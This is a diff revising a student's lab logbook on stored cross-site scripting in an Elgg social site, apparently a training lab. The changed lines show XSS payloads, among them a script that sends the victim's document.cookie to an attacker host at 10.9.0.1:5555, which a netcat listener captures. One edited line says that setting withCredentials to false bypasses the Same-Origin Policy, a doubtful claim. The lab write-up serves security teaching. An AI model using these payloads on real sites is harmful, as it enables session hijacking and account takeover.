@@ -18,29 +18,32 @@
 <script>alert('XSS');</script>
 ```
 
-- After that, we logged out of Samy's account and logged in as Charlie
-
-- When we searched for Samy's account and viewed it, an alert message with 'XSS' was displayed in the screen.
+- After logging in as Charlie and viewing Samy's profile, an alert message with 'XSS' was successfully displayed, confirming the vulnerability.
 
 ![Image 5](/assets/LOGBOOK7/7_task1_result.png)
 
 ## Task 2 - Posting a Malicious Message to Display Cookies
 
-- We edited Samy's 'About me' section with the foolowing script in order to display user's cookies when it views Samy's profile.
+- Samy's profile was edited with a script to retrieve and display the victim's cookies.
 
 ```bash
 <script>alert(document.cookie);</script>
 ```
 
-- We logged out of Samy's and looged in as Charlie again and searched for Samy's account.
-
-- When Charlie views the account, an alert message is displayed with his own cookies.
+- We logged in as Charlie again and viewed Samy's account. An alert message containing Charlie's cookies was displayed.
 
 ![Image 7](/assets/LOGBOOK7/7_task2_result.png)
 
 ## Task 3 - Stealing Cookies from the Victim’s Machine
 
-- In Task 3 the main goal is for the attacker to steall victim's cookies. Therefore, instead of only displaying user's cookies to himself as an alert message as we did in Task 2, we need to send those cookies to the attacker in a HTTP request.
+- In this task, the main goal is to enable the attacker to steal the victim's cookies. Therefore, instead of only displaying the victim's cookies in an alert message as we did previously, we forced the browser to send those cookies to the attacker.
+
+- The attacker ran a netcat listener on the host machine (10.9.0.1) on port 5555 to capture the incoming HTTP request.
+
+```bash
+$ nc -lknv 5555
+Listening on 0.0.0.0 5555
+``` 
 
 - In order to do so, we inserted a script in Samy's profile with an `<img>` tag and its `src` attribute pointing to the attacker's machine.
 
@@ -48,16 +51,9 @@
 <script>document.write('<img src="http://10.9.0.1:5555?c=' + escape(document.cookie) + '" >');</script>
 ```
 
-- When script is executed, browser tries to load the image from the URL specied in `src` and, as a result of that, sends a HTTP GET request to attacker's machine containing the victim's cookies.
+- Once script is executed, browser tries to load the image from the URL specied in `src` and, as a result of that, sends a HTTP GET request to attacker's machine containing the victim's cookies.
 
-???
-- We runned the following command in the terminal in order to print the request sent to the attacker.
-
-```bash
-$ nc -lknv 5555
-``` 
-
-- Logged in as Charlie and viewd Samy's profile. As a result of that, the HTTP GET request that was sent to the attacker containing Charlie's cookies when script was executed was printed in the terminal as we can see in line `GET /?c=Elgg%3D8910hqe2uqdru06fnnemuu2efm HTTP/1.1`.
+- When Charlie viewed Samy's profile, the netcat listener successfully captured the HTTP request containing Charlie's session cookies.
 
 ![Image 9](/assets/LOGBOOK7/7_task3_result.png)
 
@@ -69,8 +65,7 @@ $ nc -lknv 5555
 
 ![Image 11](/assets/LOGBOOK7/7_task4_url.png)
 
-???
-- From the code provided to us in the lab guide, we modified the `var sendurl` with our target URL and added `Ajax.withCredentials=false;` in order to prevent browser blocking request because of the Same Origin Policy.
+- From the code provided to us in the lab guide, we modified the `var sendurl` with our target URL and added `Ajax.withCredentials=false;` to bypass the browser's strict Same-Origin Policy (SOP) enforcement.
 
 ```bash
 <script type="text/javascript">
@@ -99,4 +94,11 @@ window.onload = function () {
 
 ![Image 14](/assets/LOGBOOK7/7_task4_friends.png)
 
+### Question 1 -  Explain the purpose of Lines 1 and 2, why are they are needed?
+
+### Question 2 - If the Elgg application only provide the Editor mode for the "About you" field, can you still launch a successful attack?
+
+
 # Question 2
+
+- The attack is an example of Stored XSS because the malicious script is permanently saved on the server via an attacker's input, and is executed by the victim's browser whenever the server renders the infected profile element.
